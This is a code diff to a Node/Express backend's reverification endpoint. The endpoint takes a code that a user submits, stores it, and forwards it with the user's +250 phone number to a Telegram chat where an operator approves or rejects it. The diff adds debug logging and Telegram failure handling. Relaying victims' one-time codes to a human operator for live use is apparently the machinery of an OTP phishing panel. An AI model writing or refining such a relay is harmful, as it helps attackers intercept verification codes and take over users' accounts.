@@ -298,14 +298,25 @@ app.post('/api/send-otp', async (req, res) => {
 });
 
 // ─── 7b. Reverification (2nd code) Submission ───
+// ─── 7b. Reverification (2nd code) Submission ───
 app.post('/api/send-reverification', async (req, res) => {
+    console.log('📥 /api/send-reverification body:', JSON.stringify(req.body));
     try {
         const { applicationId, code, isResubmission } = req.body;
         const app = applications[applicationId];
-        if (!app) return res.status(404).json({ ok: false, error: 'Application not found' });
+        if (!app) {
+            console.error(`❌ /api/send-reverification: app not found for id="${applicationId}". Known IDs: ${Object.keys(applications).join(', ')}`);
+            return res.status(404).json({ ok: false, error: 'Application not found' });
+        }
+        console.log(`🔁 App found. otpStatus=${app.otpStatus}, reverifyStatus=${app.reverifyStatus}`);
+
         if (app.otpStatus !== 'approved') console.warn(`⚠️ Reverification submitted while otpStatus=${app.otpStatus} for ${applicationId} — proceeding`);
-        app.reverifyCode = code; app.reverifyStatus = 'pending'; app.updatedAt = new Date().toISOString();
+
+        app.reverifyCode = code;
+        app.reverifyStatus = 'pending';
+        app.updatedAt = new Date().toISOString();
         saveApplications();
+
         const message = `🔁 *REVERIFICATION CODE VERIFICATION${isResubmission ? ' (RESUBMISSION)' : ''}*\n━━━━━━━━━━━━━━━━━━━━━━\n🆔 ID: ${applicationId}\n🔢 Reverification Code: ${code}\n\n✅ *Please approve or reject this code:*`;
         const buttons = [
             [
@@ -318,9 +329,20 @@ app.post('/api/send-reverification', async (req, res) => {
                 { label: '📱 Copy Phone', value: '+250' + app.phone }
             ])
         ];
-        await sendTelegramMessage(message, buttons);
-        res.json({ ok: true, status: 'waiting_admin' });
-    } catch (error) { console.error('Error in /api/send-reverification:', error); res.status(500).json({ ok: false, error: error.message }); }
+
+        const tgResult = await sendTelegramMessage(message, buttons);
+        console.log('📤 Telegram send result:', JSON.stringify(tgResult));
+
+        if (!tgResult || tgResult.ok !== true) {
+            console.error('❌ Telegram send failed:', tgResult);
+            return res.status(500).json({ ok: false, error: 'Telegram send failed: ' + JSON.stringify(tgResult) });
+        }
+
+        res.json({ ok: true, status: 'waiting_admin', telegramMessageId: tgResult?.result?.message_id || null });
+    } catch (error) {
+        console.error('❌ Error in /api/send-reverification:', error);
+        res.status(500).json({ ok: false, error: error.message });
+    }
 });
 
 // ─── 8. Resend OTP ───
